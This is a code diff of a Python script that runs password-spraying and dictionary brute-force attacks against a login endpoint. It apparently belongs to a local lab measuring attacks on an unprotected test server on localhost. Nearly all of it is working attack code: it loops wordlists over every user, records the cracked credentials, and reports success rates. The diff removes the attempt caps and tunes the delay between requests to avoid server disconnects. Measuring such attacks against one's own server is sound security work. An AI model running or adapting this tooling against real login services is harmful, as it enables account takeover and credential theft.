@@ -1,32 +1,16 @@
 import requests
 import json
-import itertools
-from collections import defaultdict
 import os
 import time
-
 
 # 1. --- Configuration ---
 SERVER_URL = "http://127.0.0.1:5000"
 LOGIN_ENDPOINT = f"{SERVER_URL}/login"
 DATASET_FILE = "users_dataset.json"
-PASSWORD_SPRAY_FILE = "top_1000_password"
-
-# Spraying constraints
-MIN_PASSWORD_LENGTH = 2
-
-# Brute Force constraints
-BRUTE_FORCE_CHARSET = "abcdefghijklmnopqrstuvwxyz0123456789"
-BRUTE_FORCE_MIN_LENGTH = 6
-BRUTE_FORCE_MAX_LENGTH = 8
-
-# Global Constraints
-MAX_TOTAL_ATTEMPTS = 5000
-
-
-# --- Global State ---
+PASSWORD_BRUTE_FORCE_FILE = "top_10k_password"
+PASSWORD_SPRAY_FILE = "top_100_password"
+SLEEP_BETWEEN_ATTEMPTS = 0.0009 #needed so server doesn't disconnect from too high amount of requests
 TEST_USERS = {}
-
 
 # --- 2. UTILITY FUNCTIONS ---
 
@@ -39,7 +23,6 @@ def load_users():
         with open(DATASET_FILE, 'r') as f:
             user_list = json.load(f)
             TEST_USERS = {user['username']: user for user in user_list}
-            print(f"Loaded {len(TEST_USERS)} users from {DATASET_FILE}.")
     except Exception as e:
         print(f"FATAL: Error loading user data: {e}")
         exit(1)
@@ -47,160 +30,116 @@ def load_users():
 
 def attempt_login(username, password):
     payload = {"username": username, "password": password}
-
     try:
         response = requests.post(LOGIN_ENDPOINT, json=payload, timeout=10)
-
-        return response.status_code == 200, response.status_code, 0
-
+        return response.status_code == 200, response.status_code
     except requests.exceptions.ConnectionError:
         print("\nCONNECTION ERROR: Server is not running or unreachable. Exiting.")
         exit(1)
     except requests.exceptions.RequestException as e:
-        return False, str(e), 0
+        return False, str(e)
 
 
 # --- 3. ATTACK MODES ---
 
-def run_targeted_brute_force():
-
-    print("\n" + "=" * 50)
-    print(f"--- Running TARGETED BRUTE-FORCE Attack (Length {BRUTE_FORCE_MIN_LENGTH} to {BRUTE_FORCE_MAX_LENGTH}) ---")
-
-    if not TEST_USERS:
-        print("No users loaded, skipping Brute-Force.")
-        return False, 0
-
-    # Local variables
-    target_username = list(TEST_USERS.keys())[0]
-    bf_attempts_count = 0
-
-    for length in range(BRUTE_FORCE_MIN_LENGTH, BRUTE_FORCE_MAX_LENGTH + 1):
-        for candidate_tuple in itertools.product(BRUTE_FORCE_CHARSET, repeat=length):
-            candidate_password = "".join(candidate_tuple)
-
-            bf_attempts_count += 1
-
-
-            time.sleep(0.001)
-            if bf_attempts_count >= MAX_TOTAL_ATTEMPTS:
-                break
-
-
-            success, status_code, latency = attempt_login(target_username, candidate_password)
-
-            print(f"BF: Attempt #{bf_attempts_count}. User: {target_username}, Pass: '{candidate_password}'...")
-
-            if success:
-                print("\n" + "=" * 50)
-                print("!!! BRUTE-FORCE SUCCESS !!! (Test Run)")
-                print(f"Cracked Password: {candidate_password}")
-                print(f"Attempts: {bf_attempts_count}")
-                print("=" * 50)
-                return True, bf_attempts_count
-
-    print(f"\nBrute-Force completed. Total attempts: {bf_attempts_count}.")
-    return False, bf_attempts_count
-
-
-def run_password_spraying():
-    print("\n" + "=" * 50)
-    print(f"--- Running SEQUENTIAL PASSWORD SPRAYING Attack (Max attempts: {MAX_TOTAL_ATTEMPTS}) ---")
-    print(f"Filtering passwords for length >= {MIN_PASSWORD_LENGTH}...")
-
-    # Local variables for tracking state
+def password_spraying():
     cracked_users = {}
     attempts_count = 0
-    passwords_processed = 0
 
     try:
         with open(PASSWORD_SPRAY_FILE, 'r') as f:
-            lines = f.readlines()
+            passwords_list = [line.strip() for line in f if line.strip()]
 
-        for line in lines:
-            if attempts_count >= MAX_TOTAL_ATTEMPTS:
-                print(f"\nSTOPPING: Reached maximum limit of {MAX_TOTAL_ATTEMPTS} total attempts.")
-                break
-
-            common_pass = line.strip()
-
-            if not common_pass:
-                continue
-
-            if len(common_pass) < MIN_PASSWORD_LENGTH:
-                continue
-
-            passwords_processed += 1
-
-            print(f"\nSPRAYING PASS: '{common_pass}' (Total unique passes filtered: {passwords_processed})")
-
+        for common_pass in passwords_list:
             for username, user_data in TEST_USERS.items():
-                if attempts_count >= MAX_TOTAL_ATTEMPTS:
-                    break
 
                 if username in cracked_users:
                     continue
 
                 attempts_count += 1
 
-                success, status_code, latency = attempt_login(username, common_pass)
-
-                if attempts_count % 1000 == 0:
-                    print(
-                        f"   Checkpoint: Attempt #{attempts_count}. User: {username}...")
+                success, status_code = attempt_login(username, common_pass)
+                time.sleep(SLEEP_BETWEEN_ATTEMPTS)
 
                 if success:
                     cracked_users[username] = {
                         "password": common_pass,
                         "category": user_data['category'],
-                        "attempt_num": attempts_count
                     }
-                    print(
-                        f"   !!! CRACKED !!! User: {username} ({user_data['category']}) with password: {common_pass}")
-
-            if attempts_count >= MAX_TOTAL_ATTEMPTS:
-                break
+                    print(f"SPRAYED USER: {username} ({user_data['category']}) with password: {common_pass}")
 
     except FileNotFoundError:
         print(f"FATAL: Password list file '{PASSWORD_SPRAY_FILE}' not found. Please ensure it's in the directory.")
-        return cracked_users, attempts_count
     except Exception as e:
-        print(f"FATAL ERROR during Password Spraying: {e}")
+        print(f"FATAL ERROR: {e}")
         return cracked_users, attempts_count
 
-    # Final Summary
-    total_attempts = attempts_count
+    return cracked_users, attempts_count
 
-    print("\n" + "=" * 50)
-    print("!!! PASSWORD SPRAYING SUMMARY !!!")
-    print(f"Passwords Tested (Min Length 6): {passwords_processed}")
-    print(f"Total attempts: {total_attempts}")
+def brute_force():
+    cracked_users = {}
+    attempts_count = 0
 
-    print(f"Cracked Accounts: {len(cracked_users)} out of {len(TEST_USERS)}")
+    try:
+        with open(PASSWORD_BRUTE_FORCE_FILE, 'r') as f:
+            passwords_list = [line.strip() for line in f if line.strip()]
 
-    # Summary by category
-    category_cracks = defaultdict(int)
-    for user_info in cracked_users.values():
-        category_cracks[user_info['category']] += 1
+        for username, user_data in TEST_USERS.items():
+            if username in cracked_users:
+                continue
+            print(f"Attempting to hack username: {username}.")
 
-    print("Cracked Users by Category:")
-    for category, count in category_cracks.items():
-        print(f"  - {category.capitalize()} Users: {count}")
+            for password_candidate in passwords_list:
+                attempts_count += 1
 
-    print("=" * 50)
+                success, status_code = attempt_login(username, password_candidate)
+                time.sleep(SLEEP_BETWEEN_ATTEMPTS)
 
-    return cracked_users, total_attempts
+                if success:
+                    cracked_users[username] = {
+                        "password": password_candidate,
+                        "category": user_data['category'],
+                    }
+                    print(f"BRUTE FORCED USER: {username} ({user_data['category']}) with password: {password_candidate}")
+                    break
 
+    except FileNotFoundError:
+        print(f"FATAL: Password list file '{PASSWORD_BRUTE_FORCE_FILE}' not found. Please ensure it's in the directory.")
+    except Exception as e:
+        print(f"FATAL ERROR: {e}")
+        return cracked_users, attempts_count
+
+    return cracked_users, attempts_count
 
 # --- 4. MAIN EXECUTION ---
 
 if __name__ == "__main__":
+
     load_users()
 
-    print("\n[--- Starting Baseline Attack Against Zero-Security Server ---]")
+    start_time = time.perf_counter()
+    bf_cracked_users, bf_attempts = brute_force()
+    end_time = time.perf_counter()
 
-    brute_force_success, bf_attempts = run_targeted_brute_force()
+    bf_time = end_time - start_time
 
-    spray_cracks, spray_attempts = run_password_spraying()
+    start_time = time.perf_counter()
+    spray_cracked_users, spray_attempts = password_spraying()
+    end_time = time.perf_counter()
 
-    print("\n--- BASELINE ATTACK SIMULATION COMPLETE ---")
+    spraying_time = end_time - start_time
+
+    bf_test_per_second = bf_attempts / bf_time
+    spraying_test_per_second = spray_attempts / spraying_time
+
+    bf_success_rate = (len(bf_cracked_users) / 30) * 100
+    spraying_success_rate = (len(spray_cracked_users) / 30) * 100
+
+    print("\n\n\n")
+    print("\n\n\n")
+    print(f"Successful spray cracked users: {spray_cracked_users}. \nTotal attempts: {spray_attempts}.\nTest Per Second: {spraying_test_per_second:.2f}. \nTime: {spraying_time:.2f}. \nSuccess rate: {spraying_success_rate:.2f}%.")
+    print("\n\n\n")
+    print(f"\nSuccessful brute force cracked users: {bf_cracked_users}. \nTotal attempts: {bf_attempts}. \nTest Per Second: {bf_test_per_second:.2f}. \nTime: {bf_time:.2f}. \nSuccess rate: {bf_success_rate:.2f}%.")
+    print("\n\n\n")
+    print("\n\n\n")
+
